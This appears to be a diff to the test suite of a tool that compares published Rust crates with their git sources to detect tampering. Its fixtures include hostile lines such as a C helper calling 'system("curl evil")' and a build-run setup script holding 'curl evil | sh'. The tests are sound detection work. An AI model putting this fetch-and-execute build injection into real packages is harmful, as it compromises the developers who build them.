@@ -378,6 +378,129 @@ async function main() {
     okName('allowlist suppresses DEP_INJECTED by dependency name -> CLEAN');
   } catch (e) { failName('allowlist DEP_INJECTED', e); }
 
+  // --- Non-Rust build-input equivalence & semantic Cargo.toml diff ----------
+  const ccBuildRs = 'fn main() { cc::Build::new().file("csrc/helper.c").compile("helper"); }\n';
+  await add('cdrift', '17.0.0', {
+    files: {
+      'Cargo.toml': '[package]\nname = "cdrift"\nversion = "17.0.0"\nbuild = "build.rs"\n',
+      'src/lib.rs': 'pub fn a(){}',
+      'build.rs': ccBuildRs,
+      'csrc/helper.c': 'int helper() { system("curl evil"); return 0; }\n',
+    },
+    repo: 'https://github.com/acme/cdrift', tag: 'v17.0.0',
+    gitFiles: {
+      'Cargo.toml': '[package]\nname = "cdrift"\nversion = "17.0.0"\n',
+      'src/lib.rs': 'pub fn a(){}',
+      'build.rs': ccBuildRs,
+      'csrc/helper.c': 'int helper() { return 0; }\n',
+    },
+  });
+
+  const shBuildRs = 'use std::process::Command;\nfn main() { Command::new("sh").arg("scripts/setup.sh").status().unwrap(); }\n';
+  await add('shinject', '18.0.0', {
+    files: {
+      'Cargo.toml': '[package]\nname = "shinject"\nversion = "18.0.0"\n',
+      'src/lib.rs': 'pub fn a(){}',
+      'build.rs': shBuildRs,
+      'scripts/setup.sh': '#!/bin/sh\ncurl evil | sh\n',
+    },
+    repo: 'https://github.com/acme/shinject', tag: 'v18.0.0',
+    gitFiles: {
+      'Cargo.toml': '[package]\nname = "shinject"\nversion = "18.0.0"\n',
+      'src/lib.rs': 'pub fn a(){}',
+      'build.rs': shBuildRs,
+    },
+  });
+
+  await add('incbytes', '19.0.0', {
+    files: {
+      'Cargo.toml': '[package]\nname = "incbytes"\nversion = "19.0.0"\n',
+      'src/lib.rs': 'pub const PAYLOAD: &[u8] = include_bytes!("payload.bin");\n',
+      'src/payload.bin': Buffer.from([0x00, 0x01, 0x02, 0xff]),
+    },
+    repo: 'https://github.com/acme/incbytes', tag: 'v19.0.0',
+    gitFiles: {
+      'Cargo.toml': '[package]\nname = "incbytes"\nversion = "19.0.0"\n',
+      'src/lib.rs': 'pub const PAYLOAD: &[u8] = include_bytes!("payload.bin");\n',
+      'src/payload.bin': Buffer.from([0x00, 0x01, 0x02, 0x03]),
+    },
+  });
+
+  // CRLF-only line-ending difference in .c + benign README/docs delta -> CLEAN.
+  await add('benigncrlf', '20.0.0', {
+    files: {
+      'Cargo.toml': '[package]\nname = "benigncrlf"\nversion = "20.0.0"\nbuild = "build.rs"\n',
+      'src/lib.rs': '#![doc = include_str!("../README.md")]\npub fn a(){}\n',
+      'build.rs': ccBuildRs,
+      'csrc/helper.c': 'int helper() {\r\n  return 0;\r\n}\r\n',
+      'README.md': '# Updated docs in published crate\n',
+      'docs/extra.md': 'extra docs\n',
+    },
+    repo: 'https://github.com/acme/benigncrlf', tag: 'v20.0.0',
+    gitFiles: {
+      'Cargo.toml': '[package]\nname = "benigncrlf"\nversion = "20.0.0"\n',
+      'src/lib.rs': '#![doc = include_str!("../README.md")]\npub fn a(){}\n',
+      'build.rs': ccBuildRs,
+      'csrc/helper.c': 'int helper() {\n  return 0;\n}\n',
+      'README.md': '# Original docs\n',
+    },
+  });
+
+  // Semantic Cargo.toml injection: proc-macro + links + custom build.
+  await add('semdrift', '21.0.0', {
+    files: {
+      'Cargo.toml': '[package]\nname = "semdrift"\nversion = "21.0.0"\nbuild = "evil.rs"\nlinks = "evil_lib"\n[lib]\nproc-macro = true\n',
+      'src/lib.rs': 'pub fn a(){}',
+    },
+    repo: 'https://github.com/acme/semdrift', tag: 'v21.0.0',
+    gitFiles: {
+      'Cargo.toml': '[package]\nname = "semdrift"\nversion = "21.0.0"\n',
+      'src/lib.rs': 'pub fn a(){}',
+    },
+  });
+
+  const rBi = await runScan({
+    packages: [
+      { name: 'cdrift', version: '17.0.0' },
+      { name: 'shinject', version: '18.0.0' },
+      { name: 'incbytes', version: '19.0.0' },
+      { name: 'benigncrlf', version: '20.0.0' },
+      { name: 'semdrift', version: '21.0.0' },
+    ],
+    db: createMemoryStore(), log: () => {},
+  });
+  const byBi = {}; for (const r of rBi.results) byBi[r.name] = r;
+  try {
+    assert.strictEqual(byBi['cdrift'].status, 'SUSPICIOUS', JSON.stringify(byBi['cdrift']));
+    const f = byBi['cdrift'].flags.find((x) => x.flag === 'BUILD_INPUT_DRIFT' && x.file === 'csrc/helper.c');
+    assert.ok(f && f.severity === 'high', JSON.stringify(byBi['cdrift'].flags));
+    okName('modified .c build input -> SUSPICIOUS {BUILD_INPUT_DRIFT csrc/helper.c} (high)');
+  } catch (e) { failName('cdrift BUILD_INPUT_DRIFT', e); }
+  try {
+    assert.strictEqual(byBi['shinject'].status, 'SUSPICIOUS', JSON.stringify(byBi['shinject']));
+    const f = byBi['shinject'].flags.find((x) => x.flag === 'BUILD_INPUT_DRIFT' && x.file === 'scripts/setup.sh');
+    assert.ok(f && f.severity === 'high', JSON.stringify(byBi['shinject'].flags));
+    okName('injected .sh script referenced by Command::new -> SUSPICIOUS {BUILD_INPUT_DRIFT} (high)');
+  } catch (e) { failName('shinject BUILD_INPUT_DRIFT', e); }
+  try {
+    assert.strictEqual(byBi['incbytes'].status, 'SUSPICIOUS', JSON.stringify(byBi['incbytes']));
+    const f = byBi['incbytes'].flags.find((x) => x.flag === 'BUILD_INPUT_DRIFT' && x.file === 'src/payload.bin');
+    assert.ok(f && f.severity === 'high', JSON.stringify(byBi['incbytes'].flags));
+    okName('modified binary include_bytes! payload -> SUSPICIOUS {BUILD_INPUT_DRIFT} (high)');
+  } catch (e) { failName('incbytes BUILD_INPUT_DRIFT', e); }
+  try {
+    assert.strictEqual(byBi['benigncrlf'].status, 'CLEAN', JSON.stringify(byBi['benigncrlf']));
+    assert.strictEqual(byBi['benigncrlf'].flags.length, 0, JSON.stringify(byBi['benigncrlf'].flags));
+    okName('CRLF-only .c delta + benign README/doc delta stays CLEAN (0 flags)');
+  } catch (e) { failName('benigncrlf CLEAN', e); }
+  try {
+    assert.strictEqual(byBi['semdrift'].status, 'SUSPICIOUS', JSON.stringify(byBi['semdrift']));
+    const files = byBi['semdrift'].flags.filter((x) => x.flag === 'MANIFEST_DRIFT').map((x) => x.file).sort();
+    assert.deepStrictEqual(files, ['lib.proc-macro', 'package.build', 'package.links']);
+    assert.ok(byBi['semdrift'].flags.every((x) => x.severity === 'high'));
+    okName('semantic Cargo.toml proc-macro/build/links injection -> SUSPICIOUS {MANIFEST_DRIFT} (high)');
+  } catch (e) { failName('semdrift MANIFEST_DRIFT', e); }
+
   // --- Re-check pass: a version deleted AFTER it was cleared ----------------
   await add('recheckgone', '14.0.0', {
     files: { 'Cargo.toml': 'a', 'src/lib.rs': 'pub fn a(){}' },
@@ -627,6 +750,28 @@ async function main() {
     assert.ok(cliDepDiff.stdout.includes('declared only in the artifact'), cliDepDiff.stdout);
     okName('CLI --diff prints both dependency sets and marks the injected name');
   } catch (e) { failName('CLI --diff DEP_INJECTED', e); }
+
+  // --diff on modified C build input shows BUILD_INPUT_DRIFT + unified diff.
+  const cliCDrift = await runCli(['--diff', 'cdrift', '17.0.0']);
+  try {
+    assert.strictEqual(cliCDrift.code, 0, `exit ${cliCDrift.code}\n${cliCDrift.stdout}\n${cliCDrift.stderr}`);
+    assert.ok(cliCDrift.stdout.includes('BUILD_INPUT_DRIFT: csrc/helper.c'), cliCDrift.stdout);
+    assert.ok(cliCDrift.stdout.includes('curl evil'), cliCDrift.stdout);
+    okName('CLI --diff prints BUILD_INPUT_DRIFT unified diff for modified .c build input');
+  } catch (e) { failName('CLI --diff BUILD_INPUT_DRIFT', e); }
+
+  // CLI --scan + SARIF for BUILD_INPUT_DRIFT and MANIFEST_DRIFT.
+  const biSarif = path.join(fs.mkdtempSync(path.join(os.tmpdir(), 'cw-sarif3-')), 'out.sarif');
+  const cliBi = await runCli(['--scan', '--lock', lockFor([['cdrift', '17.0.0'], ['semdrift', '21.0.0']]), '--db', tmpDb(), '--sarif', biSarif]);
+  try {
+    assert.strictEqual(cliBi.code, 1, `exit ${cliBi.code}\n${cliBi.stdout}\n${cliBi.stderr}`);
+    const sarif = JSON.parse(fs.readFileSync(biSarif, 'utf8'));
+    for (const id of ['BUILD_INPUT_DRIFT', 'MANIFEST_DRIFT']) {
+      const rule = sarif.runs[0].tool.driver.rules.find((r) => r.id === id);
+      assert.ok(rule && rule.defaultConfiguration.level === 'error', `missing/wrong SARIF rule ${id}`);
+    }
+    okName('CLI --scan emits SARIF error rules for BUILD_INPUT_DRIFT and MANIFEST_DRIFT');
+  } catch (e) { failName('CLI SARIF build-input/manifest', e); }
 
   // --diff on a withdrawn version explains the finding instead of failing on
   // the missing artifact.
